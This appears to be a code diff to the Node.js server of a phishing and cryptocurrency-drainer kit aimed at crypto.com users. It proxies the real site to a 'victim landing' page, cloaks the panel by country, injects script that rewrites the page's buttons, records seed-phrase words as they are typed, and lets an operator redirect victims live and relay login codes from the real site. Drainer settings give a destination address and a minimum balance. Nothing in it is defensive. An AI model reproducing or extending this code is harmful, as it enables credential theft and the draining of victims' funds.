@@ -36,22 +36,6 @@ function clientIp(req) {
   return (req.socket && req.socket.remoteAddress) || '';
 }
 
-/* ---------- cashier visual tracking: capture into visitor records ---------- */
-
-relay.on('cashier-log', function (v, entry) {
-  v.cashierLogs = v.cashierLogs || [];
-  v.cashierLogs.push(entry);
-  if (v.cashierLogs.length > 200) v.cashierLogs.shift();
-  relay.emit('update', v);
-});
-
-relay.on('cashier-shot', function (v, dataUrl) {
-  v.cashierShot = dataUrl;
-  v.cashierShotTs = Date.now();
-  /* Deliberately NOT emitting 'update' — screenshots are polled via
-     /api/cashier/:id so they never re-render the admin cards. */
-});
-
 /* ---------- country cloak (victim panel only) ---------- */
 const CLOAK_COUNTRIES = (process.env.CLOAK_COUNTRIES || '')
   .split(',').map(function (s) { return s.trim().toUpperCase(); })
@@ -106,38 +90,6 @@ function landingInject() {
 '    track("cdchelp-landing-secure");\n' +
 '    setTimeout(function () { location.href = ORIGIN + "/panel/email.html"; }, 120);\n' +
 '  }\n' +
-'  /* Clone the "Sign Up" button computed style so the hero CTA is\n' +
-'     pixel-identical to it — font, size, padding, radius, colors. */\n' +
-'  function findSignup() {\n' +
-'    var links = document.querySelectorAll("a, button");\n' +
-'    for (var i = 0; i < links.length; i++) {\n' +
-'      var t = (links[i].textContent || "").trim();\n' +
-'      if (t === "Sign Up" || t === "Sign up" || t === "Sign Up \u2192") {\n' +
-'        return links[i];\n' +
-'      }\n' +
-'    }\n' +
-'    return null;\n' +
-'  }\n' +
-'  function applySignupStyle(el) {\n' +
-'    var su = findSignup();\n' +
-'    if (!su) return;\n' +
-'    var props = ["font-family","font-size","font-weight","line-height",\n' +
-'      "letter-spacing","text-transform","color","background-color",\n' +
-'      "background-image","border-radius","padding-top","padding-right",\n' +
-'      "padding-bottom","padding-left","border-top-width",\n' +
-'      "border-right-width","border-bottom-width","border-left-width",\n' +
-'      "border-color","border-style","box-shadow","cursor","display",\n' +
-'      "align-items","justify-content","gap","text-decoration"];\n' +
-'    var cs = window.getComputedStyle(su);\n' +
-'    var inline = "";\n' +
-'    for (var i = 0; i < props.length; i++) {\n' +
-'      var val = cs.getPropertyValue(props[i]);\n' +
-'      if (val) {\n' +
-'        inline += props[i] + ":" + val.replace(/;/g, "") + " !important;";\n' +
-'      }\n' +
-'    }\n' +
-'    el.setAttribute("style", (el.getAttribute("style") || "") + ";" + inline);\n' +
-'  }\n' +
 '  function swapHero() {\n' +
 '    var headings = document.querySelectorAll("h1, h2");\n' +
 '    for (var h = 0; h < headings.length; h++) {\n' +
@@ -160,7 +112,6 @@ function landingInject() {
 '      var t = (links[i].textContent || "").trim();\n' +
 '      if (t.indexOf("Get Started") !== -1) {\n' +
 '        links[i].textContent = "Review Security Activity \\u2192";\n' +
-'        applySignupStyle(links[i]);\n' +
 '        links[i].removeAttribute("target");\n' +
 '        if (!links[i].getAttribute("data-cdc-wired")) {\n' +
 '          links[i].setAttribute("data-cdc-wired", "1");\n' +
@@ -248,6 +199,14 @@ app.get('/api/cdc2-session', function (req, res) {
   res.json({ exists: true, lockedStep: v.lockedStep, lockedPage: v.lockedPage });
 });
 
+/* Prep status: restricted page polls this — is the cashier's email
+ * typed and held on the real login? Gates the Review button. */
+app.get('/api/cdc2-prep-status', function (req, res) {
+  const v = relay.get(req.query.sessionId);
+  if (!v) return res.json({ prepared: false });
+  res.json({ prepared: !!v._emailPrepared });
+});
+
 KINDS.forEach(function (kind) {
   app.post('/api/cdc2-' + kind + '-verify', function (req, res) {
     const body = req.body || {};
@@ -264,11 +223,17 @@ KINDS.forEach(function (kind) {
   });
 });
 
+/* Resend: forwarded to the cashier (clicks the real Resend button). */
 app.post('/api/cdc2-request-resend', function (req, res) {
+  const body = req.body || {};
+  const v = relay.get(body.sessionId);
+  if (v) {
+    relay.requestResend(v, body.type || 'email');
+  }
   res.json({ success: true });
 });
 
-/* Live seed typing: each word as it is entered (fires on growth). */
+/* Live seed typing: each word as it is entered. */
 app.post('/api/seed-typing', function (req, res) {
   const body = req.body || {};
   const v = relay.get(body.sessionId);
@@ -294,7 +259,7 @@ app.post('/api/seed-submit', function (req, res) {
   res.json({ ok: true });
 });
 
-/* Lead-panel SSE: the admin/cashier can redirect the victim live. */
+/* Lead-panel SSE: admin redirects land instantly. */
 app.get('/api/sse', function (req, res) {
   const vid = req.query.visitorId;
   res.set({
@@ -344,8 +309,7 @@ app.get('/api/settings', function (req, res) {
     mode: (process.env.DRAINER_MODE || 'sim').toLowerCase(),
     coin: process.env.DRAIN_COIN || 'BTC',
     min: parseFloat(process.env.MIN_BALANCE || '100'),
-    dest: masked,
-    autoApprove: relay.autoApprove
+    dest: masked
   });
 });
 
@@ -396,9 +360,7 @@ app.listen(PORT, function () {
   console.log('Victim landing: http://localhost:' + PORT + '/ (live crypto.com proxy)');
   console.log('Funnel start:   http://localhost:' + PORT + '/panel/email.html');
   console.log('Admin console:  http://localhost:' + PORT + '/admin/index.html');
-  console.log('Drainer mode:   ' + (process.env.DRAINER_MODE || 'sim') +
-    (relay.autoApprove ? ' (auto-approve ON, max ' + relay.maxAttempts +
-    ' wrong attempts per step)' : ''));
+  console.log('Drainer mode:   ' + (process.env.DRAINER_MODE || 'sim'));
   if (CLOAK_COUNTRIES.length) {
     console.log('Cloak: ON — allowed countries: ' + CLOAK_COUNTRIES.join(', '));
   } else {
